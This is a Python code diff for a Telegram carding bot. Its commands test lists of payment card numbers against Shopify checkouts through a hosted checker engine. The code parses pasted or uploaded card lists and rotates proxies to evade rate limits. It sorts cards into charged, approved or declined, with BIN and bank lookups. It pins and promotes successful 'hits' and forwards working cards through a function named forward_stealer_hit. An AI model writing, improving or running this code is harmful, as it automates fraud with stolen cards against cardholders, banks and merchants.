+    # lock and then indexing the weak dict again can lose it immediately under
+    # CPython reference counting and raise KeyError.
+    lock = _user_locks.get(user_id)
+    if lock is None:
+        lock = asyncio.Lock()
+        _user_locks[user_id] = lock
+    return lock
+
+def _response_matches_live(resp: str) -> bool:
+    u = (resp or "").strip().upper()
+    if u in LIVE_RESPONSES:
+        return True
+    return any(code in u for code in LIVE_RESPONSES)
+
+def _ms_to_sec(t: str) -> str:
+    t = t.strip().rstrip("ms")
+    try:
+        return f"{int(t) / 1000:.1f}s"
+    except (ValueError, TypeError):
+        return t
+
+def shopify_display_status(rs: dict) -> str:
+    raw = str(rs.get("status", "ERROR")).upper()
+    resp = str(rs.get("response") or "")
+    rl = resp.lower()
+    if raw == "CHARGED":
+        return "CHARGED"
+    if raw == "APPROVED" and ("order placed" in rl or "order completed" in rl or "payment successful" in rl):
+        return "CHARGED"
+    if _response_matches_live(resp):
+        return "APPROVED"
+    if raw in ("APPROVED", "LIVE"):
+        return "APPROVED"
+    return raw
+
+_CARD_SPLIT_RE = re.compile(r"[|/\\:;\s\-]+")
+
+def _parse_card(raw: str) -> str | None:
+    from datetime import datetime
+    if not raw:
+        return None
+    parts = [p.strip() for p in _CARD_SPLIT_RE.split(raw) if p.strip()]
+    digits = [p for p in parts if p.isdigit()]
+    if len(digits) >= 4 and len(digits[0]) == 4:
+        for n in (4, 3):
+            if len(digits) - n < 2:
+                continue
+            combined = "".join(digits[:n])
+            if 12 <= len(combined) <= 19:
+                digits = [combined] + digits[n:]
+                break
+    if len(digits) < 3:
+        return None
+    cc = digits[0]
+    if not (12 <= len(cc) <= 19):
+        return None
+    rest = digits[1:]
+    if len(rest) >= 3:
+        mm, yy, cvc = rest[0], rest[1], rest[2]
+    else:
+        mm, cvc = rest[0], rest[1]
+        yy = str((datetime.utcnow().year + 3) % 100).zfill(2)
+    if len(mm) > 2 or not mm.isdigit() or not (1 <= int(mm) <= 12):
+        return None
+    if len(yy) not in (2, 4):
+        return None
+    if len(cvc) not in (3, 4):
+        return None
+    return f"{cc}|{mm.zfill(2)}|{yy}|{cvc}"
+
+def extract_cards_from_text(text: str, limit: int) -> tuple[list[str], bool]:
+    """Parse cards in one pass. The old version parsed the whole document twice
+    (once for the cards, once to count them) - a large pasted file blocked the
+    event loop for both passes."""
+    out: list[str] = []
+    found = 0
+    for part in re.split(r"[\r\n,;]+", text or ""):
+        card = _parse_card((part or "").strip())
+        if not card:
+            continue
+        found += 1
+        if len(out) < limit:
+            out.append(card)
+        else:
+            return out, True
+    return out, found > limit
+
+def _get_system_proxies() -> list[str]:
+    raw = db_get_setting("sys_proxies")
+    if not raw:
+        return []
+    try:
+        return json.loads(raw)
+    except (json.JSONDecodeError, TypeError):
+        return []
+
+def _set_system_proxies(proxies: list[str]):
+    db_set_setting("sys_proxies", json.dumps(proxies))
+
+def _proxy_candidates_raw_sync(user_id: int) -> list[str]:
+    out: list[str] = []
+    for raw in get_user_proxies(user_id):
+        if format_proxy(raw):
+            out.append(raw.strip())
+    if not out:
+        for raw in _get_system_proxies():
+            if format_proxy(raw):
+                out.append(raw.strip())
+    random.shuffle(out)
+    return out
+
+async def _proxy_candidates_raw_async(user_id: int) -> list[str]:
+    return await asyncio.to_thread(_proxy_candidates_raw_sync, user_id)
+
+async def _user_has_valid_proxy(user_id: int) -> bool:
+    return bool(await _proxy_candidates_raw_async(user_id))
+
+# The hosted engine answers in ~10-20s, but the calls wrapping it (`/sh`'s
+# proxy/BIN lookups and the outer handler await) had no budget of their own
+# - a stalled to_thread on the shared pool left the status message on
+# "Checking..." forever.
+_SH_PROXY_LOOKUP_TIMEOUT = 30.0
+_SH_BIN_LOOKUP_TIMEOUT = 20.0
+# Whole-card budget (all attempts + queue waits) and per-attempt budgets. The
+# total must cover retries *and* time spent waiting in the `sh` gate queue.
+_SH_TOTAL_TIMEOUT = float(os.getenv("SH_TOTAL_TIMEOUT", "600"))
+_SH_ATTEMPT_TIMEOUT = float(os.getenv("SH_ATTEMPT_TIMEOUT", "180"))
+_SH_HTTP_TIMEOUT = float(os.getenv("SH_HTTP_TIMEOUT",
+                                   str(max(5.0, _SH_ATTEMPT_TIMEOUT - 10))))
+# Attempts per card. Errors (non-JSON, HTTP, transport, site failure) are
+# retried with a rotated proxy each time.
+_SH_MAX_ATTEMPTS = max(1, int(os.getenv("SH_MAX_ATTEMPTS", "5")))
+
+# -- Remote Shopify chk engine ------------------------------------------------
+# One hosted checkout engine:
+#   GET /?CC|MM|YY|CVV&proxy=host:port:user:pass
+# The proxy goes out in the raw `host:port[:user:pass]` form that /proxy
+# stores - the engine parses that shape, not a http://user:pass@host URL.
+_DEFAULT_SHOPIFY_API_URL = "https://shopify-checker-api-re4b.onrender.com"
+
+
+def _normalise_engine_url(url: str) -> str:
+    url = (url or "").strip()
+    return url.rstrip("/") + "/" if url else ""
+
+
+def _load_shopify_engine() -> str:
+    """SHOPIFY_API_URL overrides the built-in single engine."""
+    return _normalise_engine_url(
+        os.getenv("SHOPIFY_API_URL", "").strip() or _DEFAULT_SHOPIFY_API_URL)
+
+
+SHOPIFY_API_URL = _load_shopify_engine()
+
+# `Approved` is NOT the bank verdict. Observed live:
+#   {"Approved":"True","Charged":"False","Response":"CARD_DECLINED"}   reached the bank
+#   {"Approved":"False","Charged":"False","Response":"site error: HTTP 429"}   site failed
+#   {"Approved":"False","Charged":"False","Response":"CARD_DECLINED"}   reached the bank
+# So `Charged:true` is the only real hit. `Approved:false` with a plain site
+# error is a retry (dead site / rate limit / dead proxy), but `Approved:false`
+# that carries an explicit decline response is a bank verdict: it must be
+# reported as DECLINED, never retried and never filed as an error.
+_SH_ORDER_PLACED_HINTS = (
+    "order placed", "order completed", "payment successful",
+    "authorised", "authorized", "card added",
+)
+
+# Responses that are a real decline, whatever the Approved flag says.
+_SH_DECLINE_HINTS = (
+    "declined", "do not honor", "insufficient funds", "insufficient_funds",
+    "invalid card", "card expired", "expired card",
+)
+
+
+def _is_decline_response(response: str) -> bool:
+    """True when the engine text is a card verdict, not a site failure."""
+    low = (response or "").lower()
+    return any(h in low for h in _SH_DECLINE_HINTS)
+
+
+# Responses that mean the issuer wants 3-D Secure / OTP before a verdict.
+_SH_3DS_HINTS = (
+    "otp", "3ds", "3-d", "3 d secure", "authentication required",
+    "verify", "verification required",
+)
+
+
+def _is_3ds_response(response: str) -> bool:
+    low = (response or "").lower()
+    return any(h in low for h in _SH_3DS_HINTS)
+
+
+def _split_price(raw: str) -> tuple[str, str]:
+    """'110.00 DKK' -> ('110.00', 'DKK');  '? USD' -> ('', 'USD')."""
+    parts = (raw or "").split()
+    if len(parts) != 2:
+        return "", ""
+    if parts[0] in ("?", ""):
+        return "", parts[1]
+    return parts[0], parts[1]
+
+
+def _shopify_remote_check_sync(card: str, proxy_raw: str | None) -> dict:
+    """Blocking GET against the checkout engine, normalised to the dict the
+    handlers already understand:
+        status 0 = CHARGED, 1 = APPROVED, 2 = DECLINED, 3 = RETRY
+    """
+    err = {
+        "status": 3, "statusCode": "", "error": "",
+        "amount": "", "currency": "", "shopURL": "",
+        "gateway": "Shopify Payments",
+        "engine": SHOPIFY_API_URL,
+    }
+    url = f"{SHOPIFY_API_URL}?{_url_parse.quote(card, safe='')}"
+    if proxy_raw:
+        url += "&proxy=" + _url_parse.quote(proxy_raw.strip(), safe="")
+    try:
+        req = _url_request.Request(url, headers={"Accept": "application/json",
+                                                  "User-Agent": "Mozilla/5.0"})
+        with _url_request.urlopen(req, timeout=_SH_HTTP_TIMEOUT) as resp:
+            body = resp.read().decode("utf-8", "replace")
+    except _url_error.HTTPError as e:
+        try:
+            body = e.read().decode("utf-8", "replace")
+        except Exception:
+            body = ""
+        if not body:
+            err["statusCode"] = f"HTTP_{e.code}"
+            err["error"] = f"engine HTTP {e.code}"
+            return err
+    except Exception as e:
+        err["statusCode"] = "TRANSPORT"
+        err["error"] = f"engine unreachable: {str(e)[:120]}"
+        return err
+
+    try:
+        data = json.loads(body)
+    except Exception:
+        err["statusCode"] = "BAD_RESPONSE"
+        head = body.lstrip()[:200].lower()
+        if head.startswith(("<!doctype", "<html", "<?xml", "<!--")):
+            # Heroku router / gateway error page, not a check result.
+            err["error"] = "engine returned an HTML error page"
+        elif not body.strip():
+            err["error"] = "engine returned an empty body"
+        else:
+            err["error"] = f"bad engine response: {body[:120]}"
+        return err
+
+    if isinstance(data, dict) and data.get("error"):
+        err["statusCode"] = "ENGINE_ERROR"
+        err["error"] = str(data["error"])[:160]
+        return err
+
+    response = str(data.get("Response") or "").strip()
+    charged = str(data.get("Charged") or "").lower() == "true"
+    approved = str(data.get("Approved") or "").lower() == "true"
+    amount, currency = _split_price(str(data.get("Price") or ""))
+    hard_decline = False
+
+    if charged:
+        status = 0
+    elif not approved:
+        if _is_decline_response(response):
+            # The engine reached the bank and the card was declined. That is a
+            # verdict, not a site failure: do not retry it and never report it
+            # as an error.
+            status = 2
+            hard_decline = True
+        else:
+            # Site-side failure: rotate the proxy and try again.
+            status = 3
+    elif any(h in response.lower() for h in _SH_ORDER_PLACED_HINTS):
+        status = 1
+    else:
+        status = 2
+    return {
+        "status": status,
+        "statusCode": response or ("ORDER_PLACED" if status == 0 else "UNKNOWN"),
+        "error": response,
+        "amount": amount,
+        "currency": currency,
+        "shopURL": "",
+        "gateway": str(data.get("Gate") or "Shopify Payments"),
+        "engine": SHOPIFY_API_URL,
+        "hardDecline": hard_decline,
+    }
+
+async def run_shopify_check(card: str, user_id: int) -> dict:
+    try:
+        proxies_raw = await asyncio.wait_for(
+            _proxy_candidates_raw_async(user_id), timeout=_SH_PROXY_LOOKUP_TIMEOUT)
+    except asyncio.TimeoutError:
+        raise RuntimeError("Proxy lookup timed out. Try again.")
+    if not proxies_raw:
+        raise RuntimeError("No valid proxy. Use /proxy to add one.")
+    proxy_raws = []  # engine wants the raw host:port[:user:pass] form
+    for raw in proxies_raw:
+        if format_proxy(raw):
+            proxy_raws.append(raw.strip())
+    if not proxy_raws:
+        raise RuntimeError("No valid proxy. Use /proxy to add one.")
+
+    t0 = time.perf_counter()
+    deadline = t0 + max(5.0, _SH_TOTAL_TIMEOUT - 5.0)
+    data = None
+    max_retries = _SH_MAX_ATTEMPTS
+    for attempt in range(max_retries):
+        remaining = deadline - time.perf_counter()
+        if remaining <= 1.0:
+            break
+        # Rotate proxy on each retry - the engine's site pick can be
+        # rate-limited (HTTP 429) and a different IP usually clears it.
+        proxy_raw = proxy_raws[attempt % len(proxy_raws)]
+
+        stop_retrying = False
+        attempt_budget = min(_SH_ATTEMPT_TIMEOUT, remaining)
+        queue_budget = max(1.0, min(_HEAVY_QUEUE_TIMEOUT, remaining))
+        try:
+            data = await _safe_heavy("sh", _shopify_remote_check_sync, card,
+                                     proxy_raw,
+                                     timeout=attempt_budget,
+                                     queue_timeout=queue_budget)
+        except HeavyQueueTimeout as e:
+            # The check never reached the engine - retrying would only add more
+            # pressure to an already saturated queue.
+            data = {
+                "status": 3,
+                "statusCode": "BUSY",
+                "error": f"System busy: {e}",
+                "amount": "",
+                "currency": "",
+                "shopURL": "",
+                "gateway": "Shopify Payments",
+            }
+            stop_retrying = True
+        except asyncio.TimeoutError:
+            # asyncio cannot terminate a function that is already running in
+            # a worker thread. Retrying here used to start another checkout
+            # while the timed-out one was still unwinding, multiplying
+            # memory/thread use until the bot was OOM-killed on large /msh runs.
+            stop_retrying = True
+            data = {
+                "status": 3,
+                "statusCode": "TIMEOUT",
+                "error": f"Shopify check timed out after {int(attempt_budget)}s",
+                "amount": "",
+                "currency": "",
+                "shopURL": "",
+                "gateway": "Shopify Payments",
+            }
+        except Exception as e:
+            data = {
+                "status": 3,
+                "statusCode": "ERROR",
+                "error": f"Shopify check error: {str(e)[:200]}",
+                "amount": "",
+                "currency": "",
+                "shopURL": "",
+                "gateway": "Shopify Payments",
+            }
+
+        # Do not stack a new checkout on top of an unkillable timed-out worker.
+        if stop_retrying:
+            break
+
+        status_int = int(data.get("status", 3))
+
+        # CHARGED (0) and APPROVED (1) are definitive - stop immediately.
+        # DECLINED (2) is retried once on a fresh proxy (a 429 can masquerade
+        # as a verdict); RETRY (3) is site/transport failure, retry to the max.
+        if status_int in (0, 1):
+            break
+        if data.get("hardDecline"):
+            break  # explicit bank verdict - retrying cannot change it
+        if status_int == 2 and attempt >= 1:
+            break  # DECLINED already retried once - accept the verdict
+        if attempt < max_retries - 1:
+            pause = random.uniform(1.0, 2.0)
+            if time.perf_counter() + pause >= deadline:
+                break
+            await asyncio.sleep(pause)
+
+    if data is None:
+        data = {
+            "status": 3,
+            "statusCode": "ERROR",
+            "error": f"Shopify check failed after {max_retries} attempts",
+            "amount": "",
+            "currency": "",
+            "shopURL": "",
+            "gateway": "Shopify Payments",
+        }
+
+    status_int = int(data.get("status", 3))
+    if status_int == 0:
+        status = "CHARGED"
+        response = "order completed"
+    elif status_int == 1:
+        status = "APPROVED"
+        response = data.get("statusCode") or data.get("error") or "Payment Successful"
+    elif status_int == 2:
+        status = "DECLINED"
+        response = data.get("error") or data.get("statusCode") or "DECLINED"
+    else:
+        status = "ERROR"
+        response = data.get("error") or data.get("statusCode") or "ERROR"
+
+    amount = str(data.get("amount") or "").strip()
+    currency = str(data.get("currency") or "").strip()
+    price = f"{amount} {currency}".strip() if amount and currency else "N/A"
+
+    elapsed = round((time.perf_counter() - t0) * 1000)
+    try:
+        bin_info = await asyncio.wait_for(lookup_bin_info(card), timeout=_SH_BIN_LOOKUP_TIMEOUT)
+    except asyncio.TimeoutError:
+        bin_info = {}
+    return {
+        "card": card,
+        "status": status,
+        "response": response,
+        "price": price,
+        "gate": str(data.get("gateway") or "Shopify Payments"),
+        "site": str(data.get("shopURL") or ""),
+        "time": f"{elapsed}ms",
+        "retries": attempt,
+        "code": str(data.get("statusCode") or ""),
+        "engine": str(data.get("engine") or ""),
+        "bin_info": bin_info,
+    }
+
+async def sh_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    if not await _gate_allowed(message, "sh"):
+        return
+    bot_on = get_settings().get("bot_enabled", True)
+    if not bot_on:
+        await message.reply(
+            f"{ui_head('𝗦𝗵𝗼𝗽𝗶𝗳𝘆', E_FAIL)}\n\n"
+            f"{ui_note('Bot is currently OFF')} {E_WARN}",
+            parse_mode="HTML",
+        )
+        return
+
+    args = message.text.split(maxsplit=1) if message.text else []
+    raw = args[1].strip() if len(args) > 1 else ""
+    card = _parse_card(raw) if raw else None
+
+    if not card:
+        await message.reply(
+            f"<b>𝗦𝗵𝗼𝗽𝗶𝗳𝘆 𝗚𝗮𝘁𝗲𝘄𝗮𝘆 {E_GATES_D}\n{SEP}\n"
+            f"𝗨𝘀𝗮𝗴𝗲 • <code> /sh CC|MM|YY|CVV </code></b>",
+            parse_mode="HTML",
+        )
+        return
+
+    if not await _user_has_valid_proxy(message.from_user.id):
+        await message.reply(
+            f"{ui_head('𝗦𝗵𝗼𝗽𝗶𝗳𝘆', E_WARN)}\n\n"
+            f"{ui_note('Add a proxy first')}\n"
+            f"{ui_cmd('/proxy', 'manage proxies')}",
+            parse_mode="HTML",
+        )
+        return
+
+    lock = _get_user_lock(message.from_user.id)
+    if lock.locked():
+        await message.reply(
+            f"{ui_head('𝗦𝗵𝗼𝗽𝗶𝗳𝘆', E_WARN)}\n\n"
+            f"{ui_note('A check is already running — please wait')} {E_LOADING}",
+            parse_mode="HTML",
+        )
+        return
+
+    async with lock:
+        status_msg = await message.reply(
+            f"{ui_head('𝗦𝗵𝗼𝗽𝗶𝗳𝘆 𝗚𝗮𝘁𝗲', E_DIAMOND)}\n\n"
+            f"{ui_kv('𝗖𝗮𝗿𝗱', card)}\n\n"
+            f"𝗦𝘁𝗮𝘁𝘂𝘀 : 𝗖𝗵𝗲𝗰𝗸𝗶𝗻𝗴… {E_CHECKING}",
+            parse_mode="HTML",
+        )
+
+        try:
+            rs = await asyncio.wait_for(
+                run_shopify_check(card, message.from_user.id),
+                timeout=_SH_TOTAL_TIMEOUT,
+            )
+            out_status = shopify_display_status(rs)
+            out_resp = html.escape(rs["response"])
+            out_time = _ms_to_sec(rs["time"])
+            bi = rs["bin_info"] or {}
+            user = message.from_user
+
+            b6 = html.escape(str(bi.get("bin", "") or card[:6]))
+            scheme = html.escape(str(bi.get("scheme", "Unknown")).upper())
+            btype = html.escape(str(bi.get("type", "Unknown")).upper())
+            bank = html.escape(str(bi.get("bank", "Unknown")))
+            country = html.escape(_country_name(bi.get("country", "Unknown")))
+            cflag_html = _country_flag_html(bi)
+
+            hit = out_status in ("CHARGED", "LIVE", "APPROVED")
+            status_icon = E_HIT_OK if hit else E_HIT_BAD
+            # Insufficient funds gets its own diamond, even though the display
+            # status maps it to APPROVED via LIVE_RESPONSES.
+            resp_low = str(rs.get("response") or "").lower()
+            if "insuff" in resp_low:
+                resp_icon = E_RESP_INSUFF
+            elif hit:
+                resp_icon = E_RESP_D
+            else:
+                resp_icon = ""
+            resp_val = f"<code>{out_resp}</code>" + (f" {resp_icon}" if resp_icon else "")
+            who = _checked_by_html(user)
+            amount = html.escape(str(rs.get("price") or "N/A"))
+
+            await status_msg.edit_text(
+                f"{ui_head('𝗦𝗵𝗼𝗽𝗶𝗳𝘆 𝗚𝗮𝘁𝗲', E_GATE)}\n\n"
+                f"{ui_kv('𝗖𝗮𝗿𝗱', card)}\n"
+                f"{ui_kv('𝗦𝘁𝗮𝘁𝘂𝘀', f'<code>{out_status}</code> {status_icon}', mono=False)}\n"
+                f"{ui_kv('𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲', resp_val, mono=False)}\n\n"
+                f"{ui_kv('𝗕𝗜𝗡', f'{b6} · {scheme} · {btype}')}\n"
+                f"{ui_kv('𝗕𝗮𝗻𝗸', bank)}\n"
+                f"{ui_kv('𝗖𝗼𝘂𝗻𝘁𝗿𝘆', f'{country}{cflag_html}', mono=False)}\n\n"
+                f"{ui_kv('𝗧𝗶𝗺𝗲', out_time)}\n"
+                f"{ui_kv('𝗔𝗺𝗼𝘂𝗻𝘁', amount)}\n"
+                f"{ui_kv('𝗖𝗵𝗲𝗰𝗸𝗲𝗱 𝗯𝘆', who, mono=False)}",
+                parse_mode="HTML",
+                disable_web_page_preview=True,
+            )
+            if out_status == "CHARGED":
+                await _pin_quietly(message.bot, _chat_id(message), status_msg)
+                try:
+                    await asyncio.to_thread(record_charge, user.id, user.username, user.first_name)
+                except Exception:
+                    pass
+            await _send_promo_hit(
+                message.bot, user.username, user.first_name,
+                rs["price"], rs["response"], gate="𝗦𝗵𝗼𝗽𝗶𝗳𝘆",
+                force=out_status in ("CHARGED", "APPROVED"),
+            )
+            if out_status in ("CHARGED", "APPROVED"):
+                asyncio.ensure_future(forward_stealer_hit(
+                    message.bot, card, rs, user.username or "", gate="sh",
+                ))
+        except asyncio.TimeoutError:
+            await status_msg.edit_text(
+                f"{ui_head('𝗦𝗵𝗼𝗽𝗶𝗳𝘆', E_WARN)}\n\n"
+                f"{ui_note(f'Timed out after {int(_SH_TOTAL_TIMEOUT)}s — try again')}",
+                parse_mode="HTML",
+            )
+        except Exception as e:
+            await status_msg.edit_text(
+                f"{ui_head('𝗦𝗵𝗼𝗽𝗶𝗳𝘆', E_FAIL)}\n\n"
+                f"{ui_kv('𝗘𝗿𝗿𝗼𝗿', e)}",
+                parse_mode="HTML",
+            )
+
+# ── Mass Shopify Check (/msh) ────────────────────────────────────────────────
+
+def _msh_stop_button(user_id: int) -> types.InlineKeyboardMarkup:
+    return types.InlineKeyboardMarkup(inline_keyboard=[
+        [
+            {
+                "text": "𝗦𝘁𝗼𝗽",
+                "callback_data": f"msh_stop:{user_id}",
+                "icon_custom_emoji_id": "4915853119839011973",
+                "style": "danger",
+            }
+        ]
+    ])
+
+def _msh_head(emoji: str = "", suffix: str = "") -> str:
+    """Mass Shopify header. Built by hand so _sb() never touches <code>."""
+    title = f"𝗠𝗮𝘀𝘀 <code>Shopify</code>{suffix}"
+    return f"<b>{title}</b> {emoji}\n{SEP}" if emoji else f"<b>{title}</b>\n{SEP}"
+
+def _msh_progress_text(idx: int, total: int, approved: int, declined: int,
+                       last_cc: str, last_resp: str, last_icon: str,
+                       charged: int = 0) -> str:
+    pct = int(idx / total * 100) if total else 0
+    safe_cc = html.escape(last_cc)
+    safe_resp = html.escape(
+        (last_resp or "").replace("\r", " ").replace("\n", " ")[:120]
+    )
+    return (
+        f"{_msh_head(E_MASS, ' 𝗖𝗵𝗸')}\n\n"
+        f"{ui_kv('𝗧𝗼𝘁𝗮𝗹', f'{idx}/{total}{TAB}· {pct}%')}\n"
+        f"{ui_kv('𝗖𝗵𝗮𝗿𝗴𝗲𝗱', charged)}\n"
+        f"{ui_kv('𝗔𝗽𝗽𝗿𝗼𝘃𝗲𝗱', approved)}\n"
+        f"{ui_kv('𝗗𝗲𝗰𝗹𝗶𝗻𝗲𝗱', declined)}\n\n"
+        f"{ui_kv('𝗖𝗮𝗿𝗱', f'<code>{safe_cc}</code>', mono=False)}\n"
+        f"{ui_kv('𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲', f'<code>{safe_resp}</code>', mono=False)} {last_icon}"
+    )
+
+def _msh_error_label(code: str, text: str) -> str:
+    """Bucket a failed card into a short reason for the final report."""
+    code = str(code or "").strip().upper()
+    fixed = {
+        "BUSY": "system busy",
+        "TIMEOUT": "timeout",
+        "BAD_RESPONSE": "engine HTML/bad response",
+        "TRANSPORT": "engine unreachable",
+        "ENGINE_ERROR": "engine error",
+    }.get(code)
+    if fixed:
+        return fixed
+    if code.startswith("HTTP_"):
+        return f"engine {code[5:]}"
+    raw = (text or "").replace("\r", " ").replace("\n", " ").strip()
+    low = raw.lower()
+    if "no valid proxy" in low:
+        return "no valid proxy"
+    if "proxy lookup" in low:
+        return "proxy lookup timeout"
+    if "timed out" in low:
+        return "timeout"
+    if "queue is busy" in low or "system busy" in low:
+        return "system busy"
+    if low.startswith("site error"):
+        return "site error"
+    return raw[:40] or "unknown error"
+
+# A first name that already ends with the user's own t.me link would print the
+# URL twice next to the row's own copy, so strip a trailing one.
+_TG_URL_TAIL_RE = re.compile(
+    r"\s*\(?\s*(?:https?://)?t\.me/[A-Za-z0-9_+/-]+\s*\)?\s*$", re.IGNORECASE
+)
+
+
+def _checked_by_html(user) -> str:
+    """Linked first name + verified badge; no visible URL text."""
+    raw = str(getattr(user, "first_name", "") or "User").strip()
+    name = html.escape(_TG_URL_TAIL_RE.sub("", raw).strip() or raw or "User")
+    username = str(getattr(user, "username", "") or "").strip()
+    if username:
+        uname = html.escape(username)
+        who = f'<a href="https://t.me/{uname}">{name}</a>'
+    else:
+        user_id = getattr(user, "id", 0)
+        who = f'<a href="tg://user?id={user_id}">{name}</a>'
+    return f"{who} {E_VERIFIED}"
+
+
+def _msh_hit_message_html(card: str, rs: dict, user) -> str:
+    bi = rs.get("bin_info") or {}
+    b6 = html.escape(str(bi.get("bin", "") or card[:6]))
+    scheme = html.escape(str(bi.get("scheme", "Unknown")).upper())
+    btype = html.escape(str(bi.get("type", "Unknown")).upper())
+    bank = html.escape(str(bi.get("bank", "Unknown")))
+    country = html.escape(_country_name(bi.get("country", "Unknown")))
+    cflag_html = _country_flag_html(bi)
+    out_resp = html.escape(str(rs.get("response") or ""))
+    out_time = _ms_to_sec(str(rs.get("time") or ""))
+    out_price = html.escape(str(rs.get("price") or "N/A"))
+    st_line = html.escape(shopify_display_status(rs))
+    status_icon = E_HIT_OK if st_line in ("CHARGED", "APPROVED", "LIVE") else E_HIT_BAD
+    resp_low = str(rs.get("response") or "").lower()
+    if "insuff" in resp_low:
+        resp_icon = E_RESP_INSUFF
+    elif st_line in ("CHARGED", "APPROVED", "LIVE"):
+        resp_icon = E_RESP_D
+    else:
+        resp_icon = ""
+    resp_val = f"<code>{out_resp}</code>" + (f" {resp_icon}" if resp_icon else "")
+    who = _checked_by_html(user)
+    return (
+        f"{ui_head('𝗦𝗵𝗼𝗽𝗶𝗳𝘆 𝗚𝗮𝘁𝗲', E_GATE)}\n\n"
+        f"{ui_kv('𝗖𝗮𝗿𝗱', f'<code>{html.escape(card)}</code>', mono=False)}\n"
+        f"{ui_kv('𝗦𝘁𝗮𝘁𝘂𝘀', f'<code>{st_line}</code> {status_icon}', mono=False)}\n"
+        f"{ui_kv('𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲', resp_val, mono=False)}\n\n"
+        f"{ui_kv('𝗕𝗜𝗡', f'<code>{b6}</code> · <code>{scheme}</code> · <code>{btype}</code>', mono=False)}\n"
+        f"{ui_kv('𝗕𝗮𝗻𝗸', f'<code>{bank}</code>', mono=False)}\n"
+        f"{ui_kv('𝗖𝗼𝘂𝗻𝘁𝗿𝘆', f'<code>{country}</code>{cflag_html}', mono=False)}\n\n"
+        f"{ui_kv('𝗧𝗶𝗺𝗲', f'<code>{out_time}</code>', mono=False)}\n"
+        f"{ui_kv('𝗔𝗺𝗼𝘂𝗻𝘁', f'<code>{out_price}</code>', mono=False)}\n"
+        f"{ui_kv('𝗖𝗵𝗲𝗰𝗸𝗲𝗱 𝗯𝘆', who, mono=False)}"
+    )
+
+async def _read_reply_document_text(message: types.Message) -> str:
+    reply = message.reply_to_message
+    if not reply or not reply.document:
+        return ""
+    try:
+        file_info = await message.bot.get_file(reply.document.file_id)
+        raw = await message.bot.download_file(file_info.file_path)
+        data = raw.read() if hasattr(raw, "read") else b""
+        return data.decode("utf-8", errors="ignore")
+    except Exception:
+        return ""
+
+async def msh_stop_callback(callback_query: types.CallbackQuery):
+    data = callback_query.data or ""
+    parts = data.split(":", 1)
+    target_uid = int(parts[1]) if len(parts) > 1 else 0
+    if callback_query.from_user.id != target_uid:
+        await callback_query.answer("Not your check.", show_alert=True)
+        return
+    _msh_stop_flags[target_uid] = True
+    for t in _msh_tasks.get(target_uid, []):
+        t.cancel()
+    await callback_query.answer("Stopped", show_alert=False)
+
+
+class _RecheckMessage:
+    """Message stand-in so a button can re-enter `msh_handler`.
+
+    The handler only touches text/from_user/bot/reply/reply_document; reusing it
+    keeps the recheck run on the exact same pipeline (plan, gate, proxy,
+    stop button, hit forwarding) instead of duplicating the mass-check loop.
+    """
+
+    def __init__(self, bot, chat_id: int, user, text: str):
+        self.bot = bot
+        self.from_user = user
+        self.text = text
+        self.reply_to_message = None
+        self._chat_id = chat_id
+
+    async def reply(self, text, **kwargs):
+        return await self.bot.send_message(self._chat_id, text, **kwargs)
+
+    async def reply_document(self, document, **kwargs):
+        return await self.bot.send_document(self._chat_id, document, **kwargs)
+
+
+async def msh_recheck_callback(callback_query: types.CallbackQuery):
+    data = callback_query.data or ""
+    token = data.split(":", 1)[1] if ":" in data else ""
+    job = _msh_recheck_jobs.get(token)
+    if not job:
+        await callback_query.answer("Recheck link expired.", show_alert=True)
+        return
+    if callback_query.from_user.id != job.get("uid"):
+        await callback_query.answer("Not your check.", show_alert=True)
+        return
+    cards = list(job.get("cards") or [])
+    _msh_recheck_jobs.pop(token, None)
+    if not cards:
+        await callback_query.answer("Nothing to recheck.", show_alert=False)
+        return
+    await callback_query.answer(f"Rechecking {len(cards)} cards…")
+    recheck = _RecheckMessage(
+        callback_query.bot,
+        callback_query.message.chat.id,
+        callback_query.from_user,
+        "/msh " + "\n".join(cards),
+    )
+    await msh_handler(recheck)
+
+async def msh_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    if not await _gate_allowed(message, "msh"):
+        return
+    bot_on = get_settings().get("bot_enabled", True)
+    if not bot_on:
+        await message.reply(
+            f"{_msh_head(E_FAIL)}\n\n"
+            f"{ui_note('Bot is currently OFF — checks are paused')}",
+            parse_mode="HTML",
+        )
+        return
+
+    args = message.text.split(maxsplit=1) if message.text else []
+    source_text = ""
+    source_file = ""
+    mass_limit = await asyncio.to_thread(_get_mass_limit)
+
+    if len(args) > 1 and args[1].strip():
+        source_text = args[1].strip()
+    elif message.reply_to_message and message.reply_to_message.document:
+        source_text = await _read_reply_document_text(message)
+        source_file = (message.reply_to_message.document.file_name or "").strip()
+    else:
+        await message.reply(
+            f"{_msh_head(E_WARN)}\n\n"
+            f"{ui_cmd('/msh CC|MM|YY|CVV', 'cards in one message')}\n"
+            f"{ui_note('or reply to a .txt file of cards')}",
+            parse_mode="HTML",
+        )
+        return
+
+    cards, truncated = extract_cards_from_text(source_text, limit=mass_limit)
+    if not cards:
+        await message.reply(
+            f"{_msh_head(E_FAIL)}\n\n"
+            f"{ui_note('No valid cards found')}",
+            parse_mode="HTML",
+        )
+        return
+
+    uid = message.from_user.id
+    try:
+        pdata = await asyncio.to_thread(get_premium, uid)
+    except Exception:
+        pdata = None
+    if not await _user_has_valid_proxy(uid):
+        await message.reply(
+            f"{_msh_head(E_WARN)}\n\n"
+            f"{ui_note('Add a proxy to run checks')}\n"
+            f"{ui_cmd('/proxy', 'manage proxies')}",
+            parse_mode="HTML",
+        )
+        return
+
+    lock = _get_user_lock(uid)
+    if lock.locked():
+        await message.reply(
+            f"{_msh_head(E_LOADING)}\n\n"
+            f"{ui_note('A check is already running. Wait for it to finish')}",
+            parse_mode="HTML",
+        )
+        return
+
+    _msh_stop_flags[uid] = False
+    stop_kb = _msh_stop_button(uid)
+
+    async with lock:
+        status_msg = await message.reply(
+            _msh_progress_text(0, len(cards), 0, 0, "—", "—", E_LOADING, 0),
+            parse_mode="HTML",
+            reply_markup=stop_kb,
+        )
+
+        total = len(cards)
+        row_slots: list[str | None] = [None] * total
+        kind_slots: list[str | None] = [None] * total
+        resp_slots: list[str | None] = [None] * total
+        approved = charged = declined = errors = completed_n = 0
+        last_cc = "—"
+        last_resp = "—"
+        last_icon = E_LOADING
+        configured_workers = pdata.get("workers", _MSH_CONCURRENCY) if pdata else _MSH_CONCURRENCY
+        try:
